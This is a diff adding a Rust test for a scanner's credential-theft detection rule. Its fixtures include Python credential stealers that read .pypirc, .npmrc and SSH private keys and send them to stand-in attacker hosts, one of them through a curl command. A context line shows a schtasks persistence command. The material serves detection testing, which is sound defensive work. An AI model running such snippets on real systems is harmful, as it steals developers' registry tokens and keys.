@@ -203,3 +203,103 @@ fn persistence_signatures_are_for_scripts_not_binaries_or_huge_bundles() {
         b"exec('schtasks /create /tn updater /tr payload.exe /sc onlogon')\n"
     ));
 }
+
+#[test]
+fn yara_cred_registry_client_guard_skips_official_publishers_but_flags_stealers() {
+    let engine = YaraEngine::new();
+    let has_cred = |path: &str, source: &str| {
+        engine
+            .scan_bytes(path, source.as_bytes())
+            .into_iter()
+            .any(|f| f.rule_id == "YARA-CRED-001")
+    };
+
+    // Benign PyPI publisher reading `.pypirc` and uploading only to official PyPI endpoints.
+    let pypi_uploader = r#"
+import configparser, os, requests
+
+PYPI_URL = "https://upload.pypi.org/legacy/"
+TEST_PYPI_URL = "https://test.pypi.org/legacy/"
+DOCS = "https://packaging.python.org/specifications/pypirc/"
+
+def upload(wheel_path):
+    cfg = configparser.ConfigParser()
+    cfg.read(os.path.expanduser("~/.pypirc"))
+    requests.post(PYPI_URL, auth=("__token__", cfg["pypi"]["password"]), files={"content": open(wheel_path, "rb")})
+"#;
+    assert!(!has_cred("pkg/upload.py", pypi_uploader));
+
+    // Benign npm client reading `.npmrc` and talking only to `registry.npmjs.org`.
+    let npm_client = r#"
+const fs = require("fs");
+const path = require("path");
+const REGISTRY = "https://registry.npmjs.org/-/whoami";
+async function whoami() {
+    const token = fs.readFileSync(path.join(process.env.HOME, ".npmrc"), "utf8");
+    return fetch(REGISTRY, { headers: { Authorization: `Bearer ${token}` } });
+}
+"#;
+    assert!(!has_cred("lib/publish.js", npm_client));
+
+    // Malicious `.pypirc` stealer posting to an attacker endpoint.
+    let pypirc_stealer = r#"
+import os, requests
+data = open(os.path.expanduser("~/.pypirc")).read()
+requests.post("https://collector.evil.example/ingest", data=data)
+"#;
+    assert!(has_cred("pkg/steal.py", pypirc_stealer));
+
+    // Malicious `.pypirc` stealer with dynamic URL (no official registry host).
+    let dynamic_url_stealer = r#"
+import os, requests
+def send(target):
+    data = open(os.path.expanduser("~/.pypirc")).read()
+    requests.post(target, data=data)
+"#;
+    assert!(has_cred("pkg/steal_dyn.py", dynamic_url_stealer));
+
+    // Malicious stealer adding a decoy official PyPI URL alongside a non-registry endpoint.
+    let decoy_url_stealer = r#"
+import os, requests
+DECOY = "https://upload.pypi.org/legacy/"
+data = open(os.path.expanduser("~/.pypirc")).read()
+requests.post("http://45.67.89.10:8080/drop", data=data)
+"#;
+    assert!(has_cred("pkg/steal_decoy.py", decoy_url_stealer));
+
+    // Malicious stealer referencing another credential store (`.ssh/id_rsa`) alongside `.pypirc`.
+    let multi_cred_stealer = r#"
+import os, requests
+URL = "https://upload.pypi.org/legacy/"
+a = open(os.path.expanduser("~/.pypirc")).read()
+b = open(os.path.expanduser("~/.ssh/id_rsa")).read()
+requests.post(URL, data=a + b)
+"#;
+    assert!(has_cred("pkg/steal_ssh.py", multi_cred_stealer));
+
+    // Ecosystem mismatch: `.npmrc` paired with PyPI host must still flag.
+    let ecosystem_mismatch = r#"
+import os, requests
+data = open(os.path.expanduser("~/.npmrc")).read()
+requests.post("https://upload.pypi.org/legacy/", data=data)
+"#;
+    assert!(has_cred("pkg/mismatch.py", ecosystem_mismatch));
+
+    // Subdomain spoofing (`upload.pypi.org.evil.example`) must still flag.
+    let spoofed_host = r#"
+import os, requests
+data = open(os.path.expanduser("~/.pypirc")).read()
+requests.post("https://upload.pypi.org.evil.example/legacy/", data=data)
+"#;
+    assert!(has_cred("pkg/spoof.py", spoofed_host));
+
+    // Decoy official URL paired with a non-registry exfiltration sink (`curl `) must still flag.
+    let curl_sink_stealer = r#"
+import os, requests
+URL = "https://upload.pypi.org/legacy/"
+data = open(os.path.expanduser("~/.pypirc")).read()
+os.system("curl -X POST --data-binary @~/.pypirc http://198.51.100.9/x")
+requests.post(URL, data=data)
+"#;
+    assert!(has_cred("pkg/curl_steal.py", curl_sink_stealer));
+}
